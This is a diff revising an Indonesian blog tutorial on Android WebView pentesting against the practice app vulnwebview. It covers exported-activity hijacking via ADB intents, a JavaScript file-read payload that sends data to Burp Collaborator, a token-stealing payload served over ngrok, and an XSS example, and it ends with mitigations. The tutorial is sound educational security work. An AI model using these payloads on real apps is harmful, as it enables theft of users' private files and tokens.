@@ -1,9 +1,9 @@
 ---
 title: Exposing Android WebView Security Risks
 date: '2024-05-14T01:53:26+07:00'
-lastmod: '2024-05-14T01:54:18+07:00'
+lastmod: '2026-12-14T03:00:00+07:00'
 url: /exposing-android-webview-security-risks/
-author: Danang Avan M
+author: Danang Avan Maulana
 categories:
 - Android
 - Infosec
@@ -12,7 +12,7 @@ tags:
 - Android Pentest
 - Infosec
 - WebView
-description: WebView adalah komponen dalam pengembangan perangkat lunak yang memungkinkan aplikasi untuk menampilkan konten web dalam aplikasi. Ini memungkinkan…
+description: 'Membedah risiko keamanan WebView di Android, yaitu exported WebView, akses file universal, JavaScript, dan JavaScript interface, lengkap dengan praktik eksploitasi dan mitigasinya.'
 wp_id: 4630
 cover:
   image: Blue-Futuristic-Cyber-Security-Presentation.png
@@ -22,50 +22,49 @@ authors:
 - dalpan
 ---
 
-WebView adalah komponen dalam pengembangan perangkat lunak yang memungkinkan aplikasi untuk menampilkan konten web dalam aplikasi. Ini memungkinkan pengembang untuk mengintegrasikan bagian dari situs web ke dalam aplikasi mobile mereka, memberikan pengguna pengalaman yang lebih mulus dan terintegrasi. WebView biasanya digunakan dalam pengembangan aplikasi Android dan iOS.
+WebView adalah komponen yang memungkinkan aplikasi menampilkan konten web di dalam aplikasi itu sendiri. Dengan WebView, developer bisa menyisipkan bagian dari situs web ke aplikasi mobile sehingga pengalaman pengguna terasa lebih mulus. Komponen serupa ada di Android maupun iOS.
 
-WebView class, yang merupakan perluasan dari *class View* di Android, dapat digunakan untuk menampilkan halaman web sebagai bagian dari activity layout yang tidak memiliki tombol navigasi ataupun address bar, yang merupakan dua bagian penting dari sebuah browser web. Secara default, tugas utama WebView adalah menampilkan halaman web.
+Di Android, kelas `WebView` adalah turunan dari kelas `View` yang menampilkan halaman web sebagai bagian dari layout activity, tanpa tombol navigasi dan address bar seperti browser biasa.
 
-Aplikasi android menggunakan WebView untuk memuat konten dan halaman HTML di dalam aplikasi. Karena fungsinya ini, implementasi WebView harus aman untuk mencegah risiko potensial bagi aplikasi.
-
-Selain itu, WebView menimbulkan risiko keamanan serius baik bagi perangkat maupun aplikasi. Saat melakukan Android assessment (penilaian), para penguji penetrasi mobile sebaiknya memperhatikan teknik-teknik berikut dan kondisi saat ini untuk menemukan potensi bahaya :
+Karena WebView memuat konten web, termasuk JavaScript, di dalam konteks aplikasi, konfigurasi yang keliru bisa menimbulkan risiko serius. Saat melakukan *Android assessment*, perhatikan pengaturan WebView berikut:
 
 - setAllowContentAccess
 - setAllowFileAccess
 - setAllowFileAccessFromFileURLs
 - setAllowUniversalAccessFromFileURLs
-- SetJavaScriptEnabled
+- setJavaScriptEnabled
+- addJavascriptInterface
 
-Untuk mengeksploitasi WebView, saya akan menguji aplikasi [Vulnerable WebView](https://github.com/t4kemyh4nd/vulnwebview), dan kemudian kita akan belajar bagaimana menyerang WebView secara manual dalam aplikasi Android.
+Untuk praktik, saya memakai aplikasi latihan [Vulnerable WebView](https://github.com/t4kemyh4nd/vulnwebview) dan menyerang WebView-nya secara manual.
 
 ![](Screenshot_1.png)
 
-### Webview are Exported
+### Exported WebView
 
-Sebelum melalukan testing, sebelumnya cek terlebih dahulu apakah Webview tersebut termuat pada aplikasi yang akan kita testing.
+Sebelum menguji, pastikan dulu aplikasi target memang memakai WebView.
 
-Karena WebView adalah bagian dari aktivitas aplikasi, kita harus mendekompilasi sebuah APK untuk memeriksa file AndroidManifest.xml dan aktivitas-aktivitasnya untuk mencari WebView yang vulnerable. disini saya menggunakan *jadx-gui* untuk melakukan decompile dan menganalisisnya.
+Karena WebView berada di dalam activity, kita perlu mendekompilasi APK untuk memeriksa `AndroidManifest.xml` dan kode activity-nya. Di sini saya memakai *jadx-gui*.
 
-Sekarang memeriksa komponen-komponen yang diekspor. dapat disimpulkan bahwa ada dua cara untuk mengekspor sebuah komponen.
+Selanjutnya periksa komponen yang diekspor. Sebuah komponen bisa diakses aplikasi lain jika:
 
-- Jika komponen secara khusus menyatakan nilai atribut sebagai “exported=true,”
-- Jika filter intent dan atribut “exported=false” ada dalam komponen,
+- komponen tersebut secara eksplisit memakai atribut `android:exported="true"`, atau
+- pada aplikasi yang menargetkan Android 11 (API 30) ke bawah, komponen memiliki `<intent-filter>` tanpa atribut `android:exported`, sehingga otomatis dianggap diekspor. Sejak Android 12, atribut ini wajib ditulis eksplisit.
 
 ![](Screenshot_2.png)
 
-Untuk memeriksa bahwa WebViews ada pada aplikasi, beberapa komponen, termasuk SupportWebView, RegistrationWebView, dan MainActivity, diekspor secara eksplisit.
+Di aplikasi ini, beberapa activity yang memuat WebView, yaitu `SupportWebView`, `RegistrationWebView`, dan `MainActivity`, diekspor secara eksplisit.
 
 ![SupportWebView](Screenshot_3.png)
 
-Jelas bahwa fungsi loadWebView memuat URL dengan menggunakan string yang diperoleh dari intent.
+Terlihat bahwa fungsi `loadWebView` memuat URL dari string yang diambil langsung dari intent, tanpa validasi.
 
 ![](Screenshot_4.png)
 
-Untuk memanfaatkan fungsi ini, aplikasi pihak ketiga dapat mengirimkan sebuah intent ke komponen ini beserta sebuah string URL, dan aplikasi target akan menerima dan menjalankan intent tersebut karena komponen ini telah diekspor. Komponen WebView dalam aplikasi target dapat diakses oleh aplikasi pihak ketiga.
+Artinya, aplikasi lain di perangkat bisa mengirim intent ke activity ini dengan URL pilihannya, dan WebView aplikasi target akan memuat URL tersebut. Inilah yang disebut *WebView hijacking*.
 
 ### Exploitation
 
-Untuk mengakses malicious URL yang dibuat oleh penyerang (attacker) dalam konteks aplikasi, saya menggunakan ADB untuk melakukan request intent ke komponen.
+Untuk simulasi, saya mengirim intent ke komponen tersebut dengan ADB. Di skenario nyata, intent yang sama dikirim oleh aplikasi berbahaya.
 
 ```
 adb shell am start -n com.tmh.vulnwebview/.RegistrationWebView --es reg_url https://tegalsec.org
@@ -77,17 +76,17 @@ Setelah menjalankan perintah tersebut, bisa dilihat bahwa tampilan dari https://
 
 ![](Screenshot_6.png)
 
-Catatan : Metode yang dijelaskan di atas hanya berfungsi jika komponen diekspor secara langsung; itu tidak berfungsi untuk komponen yang diekspor oleh filter intent.
+*Catatan: intent di atas langsung menyebut nama komponen (explicit intent). Untuk komponen yang hanya bisa dijangkau lewat intent-filter, kirim intent dengan action atau data yang cocok dengan filter tersebut.*
 
 ### setAllowUniversalAccessFromFileURLs enabled for WebView
 
-Penyerang dapat membaca file lokal menggunakan JavaScript dan mengirimkannya ke domain yang dikendalikan oleh penyerang.
+Jika pengaturan ini aktif, halaman yang dimuat dari `file://` boleh mengakses konten dari *origin* mana pun, termasuk file lokal lain. Penyerang bisa membaca file lokal dengan JavaScript lalu mengirimnya ke server miliknya. Pengaturan ini sudah *deprecated* dan bernilai `false` secara default sejak Android 4.1, jadi hanya berbahaya jika developer sengaja mengaktifkannya.
 
-Jika WebView diekspor, ini bisa sangat berbahaya karena memungkinkan penyerang membaca file apa pun yang mungkin bersifat pribadi bagi aplikasi tersebut.
+Jika WebView-nya juga diekspor, risikonya jauh lebih besar, karena penyerang bisa mencuri file privat aplikasi seperti shared preferences dan database.
 
 ### Exploitation
 
-Sekarang kita coba buat exploit menggunakan javascript untuk melakukan Arbitrary file read, disini saya menggunakan bantuan burp collaborator
+Berikut exploit JavaScript untuk *arbitrary file read*, dengan Burp Collaborator sebagai penerima data:
 
 ```
 <script>
@@ -108,7 +107,7 @@ load(url)
 
 ![](Screenshot_9.png)
 
-Pindahkan file payload.html tersebut ke /sdcard menggunakan adb, dan jalankan exploitnya
+Salin `payload.html` ke `/sdcard` dengan `adb push`, lalu jalankan exploit-nya. Di Android versi baru dengan *scoped storage*, aplikasi target belum tentu bisa membaca `/sdcard`, sehingga di skenario nyata penyerang biasanya memancing aplikasi target menyimpan file payload di direktorinya sendiri.
 
 ```
 adb shell am start -n com.tmh.vulnwebview/.RegistrationWebView --es reg_url "file:///sdcard/payload.html"
@@ -118,33 +117,33 @@ adb shell am start -n com.tmh.vulnwebview/.RegistrationWebView --es reg_url "fil
 
 ![](Screenshot_10.png)
 
-Pada titik ini, kita sudah dapat menerima ping melalui burp collaborator kita.
+Burp Collaborator menerima request berisi isi file dalam bentuk base64.
 
 ![](Screenshot_11.png)
 
 ### JavaScript Enabled with Interface for WebView
 
-Dengan menambahkan pengaturan ini, developer dapat mengaktifkan JavaScript di WebView.
+Pengaturan ini mengaktifkan JavaScript di WebView (defaultnya nonaktif):
 
 ```
 webView.getSettings().setJavaScriptEnabled(true);
 ```
 
-Menambahkan konfigurasi ini menciptakan interface antara JavaScript halaman web dan di *client-side* aplikasi. Artinya, JavaScript pada halaman web dapat mengakses dan menyuntikkan kode kedalam aplikasi
+Lalu `addJavascriptInterface` membuat jembatan antara JavaScript di halaman web dan kode Java/Kotlin aplikasi. JavaScript di halaman mana pun yang dimuat WebView itu bisa memanggil method yang diberi anotasi `@JavascriptInterface`. Di Android 4.1 ke bawah, celah ini bahkan bisa berujung RCE lewat *reflection*.
 
 ```
 webView.addJavascriptInterface(new WebAppInterface(this), "Android");
 ```
 
-Jika aktivitas ini diekspor, ini bisa berisiko dan memberikan penyerang akses ke berbagai serangan, termasuk XSS dan pencurian token aplikasi.
+Jika activity-nya diekspor dan URL-nya bisa dikendalikan penyerang, halaman milik penyerang bisa memanggil method tersebut, misalnya untuk mencuri token, selain juga menjalankan XSS.
 
 ### Exploitation
 
-Untuk mengeksploitasi skenario ini, kita tidak dapat menggunakan WebView yang sama seperti di atas karena tidak menggunakan interface. Oleh karena itu, kita akan menggunakan WebView lain yang telah menggunakan interface tersebut.
+WebView di `RegistrationWebView` tidak memakai interface, jadi kita beralih ke activity lain yang memakainya.
 
 ![](Screenshot_12.png)
 
-Kita dapat menggunakan WebView support karena JavaScript sudah diaktifkan bersamaan dengan penggunaan interface yang bernama “Android”.
+`SupportWebView` mengaktifkan JavaScript dan mendaftarkan interface bernama `Android`. Payload berikut memanggil method `getUserToken()` dari interface tersebut:
 
 ```
 <script type="text/javascript">
@@ -152,9 +151,7 @@ document.write("token: " + Android.getUserToken());
 </script>
 ```
 
-Script tersebut menghasilkan token dari objek Android, yang merupakan nama interface, dan metode `getUserToken()`.
-
-Untuk mengeksploitasinya kita bisa menggunakan Ngrok.
+Simpan payload sebagai `payload.html`, jalankan web server lokal, lalu buka aksesnya ke internet dengan ngrok:
 
 ```
 ngrok http 80
@@ -162,17 +159,17 @@ ngrok http 80
 
 ![](Screenshot_17.png)
 
-Untuk mengeksploitasinya kita bisa menuliskan command :
+Kirim intent ke `SupportWebView` dengan URL ngrok tadi:
 
 ```
-adb shell am start -n com.tmh.vulnwebview/.SupportWebView --es support_url "https://{NGROK}/payload.html
+adb shell am start -n com.tmh.vulnwebview/.SupportWebView --es support_url "https://{NGROK}/payload.html"
 ```
 
 ![](Screenshot_16.png)
 
 ![](0_MTrD7RT2USPjEdme.webp)
 
-Kita juga bisa mencoba serangan XSS cukup dengan mengubah baris document.write dengan payload XSS kita.
+Kita juga bisa menjalankan XSS cukup dengan mengganti baris `document.write` dengan payload XSS:
 
 ```
 <script type="text/javascript">
@@ -182,15 +179,22 @@ alert("XSS by Tegalsec");
 
 ![](Screenshot_15.png)
 
-Munkin itu saja yang bisa saya tuliskan mengenai *“Exposing Android WebView Security Risks”* yang secara point ada  4 kerentanan terkait WebViews yang saya tulis secara ringkas :
+Ringkasnya, ada empat risiko WebView yang dibahas di sini:
 
-- Exported WebView (WebView Hijacking)
-- Universal File access from file is enabled for WebView (File Theft)
-- Use of setJavaScript Enabled (XSS)
-- Javascript Interface (token stealing)
+- Exported WebView (*WebView hijacking*)
+- `setAllowUniversalAccessFromFileURLs` aktif (pencurian file)
+- `setJavaScriptEnabled` dengan URL yang bisa dikendalikan penyerang (XSS)
+- JavaScript interface (pencurian token)
 
-Referensi :
+### Mitigasi
 
-- Exploiting Android WebView Vulnerabilities | Redfox Security
-- Android security checklist: WebView | Oversecured Blog
-- Build web apps in WebView  |  Android Developers
+- Jangan ekspor activity yang memuat WebView kecuali benar-benar perlu (`android:exported="false"`).
+- Validasi URL sebelum dimuat. Izinkan hanya skema `https` dan domain yang sudah ditentukan (*allowlist*).
+- Biarkan `setAllowFileAccess`, `setAllowFileAccessFromFileURLs`, dan `setAllowUniversalAccessFromFileURLs` bernilai `false`. Untuk file lokal, gunakan `WebViewAssetLoader`.
+- Aktifkan JavaScript hanya jika diperlukan, dan jangan pasang `addJavascriptInterface` di WebView yang bisa memuat konten tak tepercaya.
+
+Referensi:
+
+- [Android security checklist: WebView (Oversecured)](https://oversecured.com/blog/android-security-checklist-webview)
+- [Build web apps in WebView (Android Developers)](https://developer.android.com/develop/ui/views/layout/webapps/webview)
+- [t4kemyh4nd/vulnwebview](https://github.com/t4kemyh4nd/vulnwebview)
